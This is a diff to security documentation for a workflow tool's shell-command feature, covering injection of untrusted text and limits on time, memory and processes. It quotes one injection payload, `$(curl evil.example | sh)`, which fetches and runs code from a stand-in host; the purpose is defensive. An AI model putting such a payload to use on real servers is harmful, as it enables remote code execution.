@@ -123,8 +123,15 @@ echo "{{ $json.message }}" >> log.txt
 ```
 
 a chat message of `$(curl evil.example | sh)` is not logged. It is run. Quotes do
-not help, because the text can hold a quote too. Text from a webhook, a form, a
-chat, an e-mail, a sheet others can edit or a model belongs in one of these:
+not help, because the text can hold a quote too.
+
+:::danger[Anybody who can send that text can then run programs on your server]
+They need no account. It is enough that a workflow with such a command is active and
+takes the text from a webhook, a form, a chat, an e-mail, a sheet others can edit, an
+AI model, or the items another workflow or a scoped key hands to a sub-workflow.
+:::
+
+Such text belongs in one of these:
 
 - **Variables.** Add `MESSAGE` with the value `{{ $json.message }}`, and write
   `"$MESSAGE"` in the command, quotes included. The shell does not read what is
@@ -161,7 +168,7 @@ reads what that user can read, such as a `config.yaml` or the database file.
 | `commands.timeout` | 30 minutes | Ends a command and everything it started. |
 | `commands.max_output_bytes` | 1 MiB | More on the standard output ends it. Of the standard error the end is kept. |
 | `commands.max_memory_mb` | 2048 | For the command and all it started together. |
-| `commands.max_processes` | 256 | The same. The kernel stops a command that starts very many at once, unless the server runs as root. |
+| `commands.max_processes` | 256 | The same. A customer's command may have four threads for each, or fewer where the container or service has a limit of its own. |
 | `commands.max_concurrent` | 4 | Commands at once. The next one waits, on its workflow's time. |
 
 A run has a [time limit](/operate/limits/) of its own, two minutes unless the
@@ -215,6 +222,11 @@ What is left open, and yours to weigh:
   filled pipes and sockets for example. Give the container or the service a limit of
   its own, as `compose.commands.yaml` does: at that one the kernel ends the command
   and not the server.
+- **Processes.** A command that starts very many at once is ended within a fraction
+  of a second, and the server always keeps room for its own. Where the kernel gives a
+  command no user namespace, as in Docker and on Ubuntu 24.04, other commands may be
+  refused a new process in that moment. Give the container a `pids_limit`, as
+  `compose.commands.yaml` does, and yours are not among them.
 - **The kernel.** A command runs on the same kernel as the server. For customers
   you do not know, a machine or container of its own is the stronger wall.
 
